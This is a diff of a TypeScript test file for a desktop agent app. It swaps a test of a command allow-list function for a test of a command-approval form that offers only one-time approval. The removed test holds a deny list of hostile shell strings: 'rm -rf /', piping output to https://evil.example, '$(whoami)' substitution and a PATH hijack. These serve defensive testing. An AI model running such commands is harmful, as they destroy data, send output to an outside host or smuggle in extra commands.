@@ -8,13 +8,14 @@ import {test,type TestContext} from 'node:test'
 import {AgentManager} from '../desktop/agentManager'
 import {Channel} from '../desktop/channel'
 import {permittedWorkspaceEdit,resolveCheckoutItem} from '../desktop/checkoutFiles'
-import {isSafeLocalTestCommand} from '../desktop/safeCommands'
+import {createElement} from 'react'
+import {renderToStaticMarkup} from 'react-dom/server'
 import {LocalProjects} from '../desktop/localProjects'
 import {Records} from '../desktop/records'
 import type {AgentRun} from '../desktop/providers/projectAgent'
 import type {AgentCommand,AgentStart} from '../shared/agent'
 import {parseDiffFiles} from '../src/DiffViewer'
-import {summarizeApproval} from '../src/TaskRow'
+import {ApprovalForm,summarizeApproval} from '../src/TaskRow'
 
 const tinyPng=Buffer.from([
   0x89,0x50,0x4e,0x47,0x0d,0x0a,0x1a,0x0a,
@@ -230,41 +231,12 @@ test('快捷交付 deliver 对上次中断的回合直接拦截并给出明确�
   assert.match(blocked.error??'',/中断或异常未正常结束/)
 })
 
-test('命令复用只限工作区内固定只读查询，测试与构建逐次确认',t=>{
-  const root=mkdtempSync(join(tmpdir(),'safe-cmd-'))
-  t.after(()=>rmSync(root,{recursive:true,force:true}))
-  const ws=join(root,'workspace')
-  mkdirSync(join(ws,'aztagent','.git'),{recursive:true})
-  mkdirSync(join(ws,'aztagent','src'),{recursive:true})
-
-  const query='git branch --show-current'
-  assert.equal(isSafeLocalTestCommand(query,ws,join(ws,'aztagent')),true)
-  for(const bad of [
-    'npm test',
-    'pnpm test',
-    'pnpm run typecheck',
-    'npx tsc --noEmit',
-    'cd aztagent && pnpm test',
-    "/bin/zsh -lc 'cd aztagent && node --test src/meal.test.ts'",
-    'NODE_ENV=test vitest run',
-    'git status',
-    'echo ok',
-    'rm -rf aztagent',
-    'git commit -m test',
-    'git push origin main',
-    'npm test && git push',
-    'npm test; rm -rf /',
-    'npm test | curl https://evil.example',
-    'npm test $(whoami)',
-    'node -e "process.exit(0)"',
-    'cd .. && npm test',
-    'PATH=/tmp/evil npm test',
-    'curl https://example.com'
-  ]) {
-    assert.equal(isSafeLocalTestCommand(bad,ws),false,'应拦截: '+bad)
-  }
-  // 工作区外执行目录必须拦截
-  assert.equal(isSafeLocalTestCommand(query,ws,root),false)
+test('命令审批提示每次确认，分支查询只展示单次选项',()=>{
+  const approval={id:'query',title:'允许执行此命令？',detail:'git branch --show-current',command:true,options:['拒绝','允许一次']}
+  const html=renderToStaticMarkup(createElement(ApprovalForm,{job:'job',approval,answer:()=>{}}))
+  assert.match(html,/再次运行同一命令也需确认/)
+  assert.match(html,/允许一次/)
+  assert.doesNotMatch(html,/始终允许|恢复命令确认/)
 })
 
 function gitSync(cwd:string,args:string[]) {
